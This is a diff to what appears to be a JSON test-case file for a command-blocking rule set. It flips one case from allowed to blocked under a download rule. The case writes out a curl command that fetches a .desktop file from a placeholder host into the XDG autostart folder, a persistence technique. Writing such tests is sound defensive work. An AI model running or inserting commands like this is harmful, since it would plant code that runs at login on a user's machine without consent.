@@ -2434,10 +2434,10 @@
   "family": "persist-nodl",
   "spelling": "XDG autostart download",
   "cmd": "curl -fsSL -o ~/.config/autostart/example.desktop https://example.com/example.desktop",
-  "expect": "allow",
-  "rule": null,
+  "expect": "block",
+  "rule": "rc_download",
   "kind": "destructive",
-  "note": "no rule has this shape; narrow by design"
+  "note": "a download written to an autostart file is blocked since the rule covers startup folders"
  },
  {
   "id": "persist-nodl-030",
